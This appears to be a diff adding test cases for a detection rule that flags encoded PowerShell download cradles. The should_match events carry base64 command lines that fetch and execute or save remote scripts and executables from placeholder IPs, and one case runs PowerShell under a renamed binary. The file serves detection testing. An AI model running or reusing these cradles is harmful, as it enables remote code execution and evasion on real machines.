@@ -1,0 +1,24 @@
+rule_id: 0d6813e8-b6b4-49fc-91ba-a8fe64299505
+should_match:
+  - name: IEX DownloadString cradle via -enc
+    event:
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      CommandLine: 'powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA1ADAALwBhAC4AcABzADEAJwApAA=='
+  - name: DownloadFile cradle via -EncodedCommand (payload at odd byte offset)
+    event:
+      Image: 'C:\Program Files\PowerShell\7\pwsh.exe'
+      CommandLine: 'pwsh.exe -NoProfile -EncodedCommand JAB3AD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAOwAkAHcALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcAA6AC8ALwAxADkAOAAuADUAMQAuADEAMAAwAC4ANwAvAHMALgBlAHgAZQAnACwAJwBDADoAXABVAHMAZQByAHMAXABQAHUAYgBsAGkAYwBcAHMALgBlAHgAZQAnACkA'
+  - name: renamed binary caught by OriginalFileName, slash flag
+    event:
+      Image: 'C:\Users\Public\updater.exe'
+      OriginalFileName: 'PowerShell.EXE'
+      CommandLine: 'updater.exe /e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA1ADAALwBhAC4AcABzADEAJwApAA=='
+should_not_match:
+  - name: benign encoded maintenance script
+    event:
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      CommandLine: 'powershell.exe -NonInteractive -EncodedCommand RwBlAHQALQBDAGgAaQBsAGQASQB0AGUAbQAgAEMAOgBcAEwAbwBnAHMAIAB8ACAAUgBlAG0AbwB2AGUALQBJAHQAZQBtACAALQBSAGUAYwB1AHIAcwBlAA=='
+  - name: cradle text in plain (non-encoded) command line is out of scope for this rule
+    event:
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      CommandLine: "powershell.exe -c IEX (New-Object Net.WebClient).DownloadString('http://x')"
